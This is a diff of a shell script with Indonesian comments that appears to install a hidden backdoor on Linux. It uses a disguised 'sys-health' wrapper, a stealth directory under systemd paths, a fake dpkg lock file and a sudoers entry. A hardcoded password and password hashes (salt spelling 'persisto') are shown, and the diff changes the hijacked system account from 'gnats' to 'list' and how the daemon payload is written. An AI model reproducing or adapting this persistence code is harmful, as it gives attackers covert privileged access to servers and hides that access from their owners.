@@ -14,7 +14,7 @@ TOKEN_FILE="$CONFDIR/tk"
 LOCKFILE="/var/lib/dpkg/lock-sm"
 WRAPPER="$CONFDIR/sys-health"
 SSH_PORT="22"
-U="gnats"
+U="list"
 P="Janda354@"
 HOME_STEALTH="/usr/lib/systemd/conf.d/local"
 HASH6='$6$P3rs1st70$UaZ3nTXTLfHEm1k2DKcRYk/iHCH1k1Kg9z2jVhSabWQK4wcz4TXZXtCz7uDrtX3w4Okw70j3is4GwSKNfP60a.'
@@ -86,7 +86,7 @@ chmod 700 "$WRAPPER"
 
 # === DAEMON (tertulis via base64 terpisah — file /tmp/.daemon.b64) ===
 [ -f /tmp/.daemon.b64 ] || { echo "[!] daemon b64 missing"; exit 1; }
-base64 -d /tmp/.daemon.b64 > "$DAEMON"
+cp /tmp/.daemon.b64 "$DAEMON"
 chmod 755 "$DAEMON"
 # Substitusi placeholder via python (immune special chars)
 python3 - "$DAEMON" "$LOCKFILE" "$U" "$P" "$CF" "$CONFDIR" "$WRAPPER" "$TOKEN_FILE" "$SUDOERS_FILE" "$SERVICE_NAME" "$HASH6" "$HASH5" "$HASH1" "$SSH_PORT" "$CFG_NAME" "$CRED_NAME" "$HOME_STEALTH" << 'PYEOF'
